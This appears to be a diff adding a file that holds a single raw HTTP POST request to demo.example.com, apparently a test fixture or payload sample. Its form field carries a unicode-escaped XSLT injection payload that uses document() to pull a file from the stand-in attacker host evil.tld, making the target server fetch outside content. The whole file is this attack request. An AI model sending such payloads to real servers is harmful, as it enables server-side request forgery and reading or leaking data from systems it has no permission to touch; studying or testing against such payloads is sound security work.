@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 161
+Connection: close
+
+file=\u003Cxsl:template match=\u0022/\u0022\u003E\u003Cxsl:copy-of select=\u0022document(\u0027http://evil.tld/x.xml\u0027)\u0022/\u003E\u003C/xsl:template\u003E
